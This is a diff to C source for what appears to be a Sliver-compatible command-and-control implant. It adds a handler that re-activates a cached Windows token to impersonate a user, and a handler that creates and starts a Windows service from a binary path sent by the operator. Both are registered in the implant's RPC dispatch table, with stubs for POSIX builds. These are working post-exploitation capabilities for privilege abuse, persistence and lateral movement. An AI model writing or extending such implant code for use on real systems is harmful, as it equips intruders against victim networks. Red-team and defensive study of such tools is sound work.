@@ -1553,6 +1553,122 @@ static int handle_memfiles_unsupported_posix(const sliver_envelope_t *req, slive
                                       "(the reference implements them with memfd on Linux)");
 }
 #endif /* !_WIN32 */
+
+/* --- v0.22: impersonate (cached token) and create-start service ------- */
+#if defined(_WIN32)
+/* ImpersonateReq { string Username = 1; } -> re-activate the token make-token cached. */
+static int sliver_impersonate_decode(const void *data, size_t len, char *user, size_t cap) {
+  sliver_reader_t r;
+  uint32_t field, wire;
+  int rc;
+
+  user[0] = 0;
+  sliver_reader_init(&r, data, len);
+  while ((rc = sliver_reader_next(&r, &field, &wire)) == 0) {
+    if (field == 1 && wire == 2) {
+      size_t n = 0;
+      const uint8_t *bytes = NULL;
+      if (sliver_reader_bytes(&r, &bytes, &n) != 0) {
+        return -1;
+      }
+      if (n >= cap) {
+        n = cap - 1;
+      }
+      memcpy(user, bytes, n);
+      user[n] = 0;
+      continue;
+    }
+    if (sliver_reader_skip(&r, wire) != 0) {
+      return -1;
+    }
+  }
+  return rc == 1 && user[0] != 0 ? 0 : -1;
+}
+
+static int handle_impersonate(const sliver_envelope_t *req, sliver_buf_t *out) {
+  char user[256];
+  if (sliver_impersonate_decode(req->data, req->data_len, user, sizeof(user)) != 0) {
+    return sliver_empty_response_encode(out, "impersonate: missing username");
+  }
+  if (sliver_impersonate_cached(user) != 0) {
+    unsigned long code = sliver_token_last_error();
+    char err[192];
+    (void)snprintf(err, sizeof(err),
+                   "impersonate: no cached token for '%s' (run make-token first)%s", user,
+                   code != 0 ? "" : "");
+    return sliver_empty_response_encode(out, err);
+  }
+  LOG_DEBUG("rpc: impersonate %s ok", user);
+  return sliver_empty_response_encode(out, NULL);
+}
+
+/* StartServiceReq { ServiceName=1, ServiceDescription=2, BinPath=3, Arguments=5 } */
+static int handle_start_service(const sliver_envelope_t *req, sliver_buf_t *out) {
+  sliver_reader_t r;
+  uint32_t field, wire;
+  int rc;
+  char name[256];
+  char bin_path[512];
+  char args[512];
+  char description[512];
+
+  name[0] = 0;
+  bin_path[0] = 0;
+  args[0] = 0;
+  description[0] = 0;
+  sliver_reader_init(&r, req->data, req->data_len);
+  while ((rc = sliver_reader_next(&r, &field, &wire)) == 0) {
+    char *dst = NULL;
+    size_t cap = 0;
+    size_t n = 0;
+    const uint8_t *bytes = NULL;
+    if (wire == 2) {
+      switch (field) {
+        case 1: dst = name; cap = sizeof(name); break;
+        case 2: dst = description; cap = sizeof(description); break;
+        case 3: dst = bin_path; cap = sizeof(bin_path); break;
+        case 5: dst = args; cap = sizeof(args); break;
+        default: break;
+      }
+    }
+    if (dst == NULL) {
+      if (sliver_reader_skip(&r, wire) != 0) {
+        return sliver_empty_response_encode(out, "start-service: malformed request");
+      }
+      continue;
+    }
+    if (sliver_reader_bytes(&r, &bytes, &n) != 0) {
+      return sliver_empty_response_encode(out, "start-service: malformed request");
+    }
+    if (n >= cap) {
+      n = cap - 1;
+    }
+    memcpy(dst, bytes, n);
+    dst[n] = 0;
+  }
+  if (name[0] == 0 || bin_path[0] == 0) {
+    return sliver_empty_response_encode(out, "start-service: ServiceName and BinPath are required");
+  }
+  if (sliver_service_create_start(name, bin_path, args, description) != 0) {
+    return sliver_empty_response_encode(out, "start-service: CreateService/StartService failed");
+  }
+  LOG_DEBUG("rpc: start-service %s ok", name);
+  return sliver_empty_response_encode(out, NULL);
+}
+#else
+static int handle_impersonate(const sliver_envelope_t *req, sliver_buf_t *out) {
+  (void)req;
+  return sliver_empty_response_encode(out, "impersonate: not supported on this platform");
+}
+
+static int handle_start_service(const sliver_envelope_t *req, sliver_buf_t *out) {
+  (void)req;
+  return sliver_empty_response_encode(out,
+                                      "start-service: creating a unit is not implemented on this "
+                                      "platform yet (systemd path scheduled in W2)");
+}
+#endif
+
 static const rpc_entry_t g_handlers[] = {
     /* PING is platform agnostic; it used to live inside the _WIN32 block, so a
      * POSIX build answered no liveness probe at all (the server then declared the
@@ -1610,11 +1726,15 @@ static const rpc_entry_t g_handlers[] = {
     {SLIVER_MSG_START_SERVICE_BY_NAME_REQ, SLIVER_MSG_START_SERVICE_BY_NAME_REQ,
      handle_service_start},
     {SLIVER_MSG_REV_TO_SELF_REQ, SLIVER_MSG_REV_TO_SELF, handle_rev2self},
+    {SLIVER_MSG_IMPERSONATE_REQ, SLIVER_MSG_IMPERSONATE, handle_impersonate},
+    {SLIVER_MSG_START_SERVICE_REQ, SLIVER_MSG_START_SERVICE, handle_start_service},
 #endif
 #if !defined(_WIN32)
     {SLIVER_MSG_KILL_SESSION_REQ, 0, handle_kill_session_posix},
     {SLIVER_MSG_SET_ENV_REQ, SLIVER_MSG_SET_ENV, handle_setenv_posix},
     {SLIVER_MSG_UNSET_ENV_REQ, SLIVER_MSG_UNSET_ENV, handle_unsetenv_posix},
+    {SLIVER_MSG_IMPERSONATE_REQ, SLIVER_MSG_IMPERSONATE, handle_impersonate},
+    {SLIVER_MSG_START_SERVICE_REQ, SLIVER_MSG_START_SERVICE, handle_start_service},
     {SLIVER_MSG_MEMFILES_LIST_REQ, SLIVER_MSG_LS, handle_memfiles_unsupported_posix},
     {SLIVER_MSG_MEMFILES_ADD_REQ, SLIVER_MSG_MEMFILES_ADD, handle_memfiles_unsupported_posix},
     {SLIVER_MSG_MEMFILES_RM_REQ, SLIVER_MSG_MEMFILES_RM, handle_memfiles_unsupported_posix},
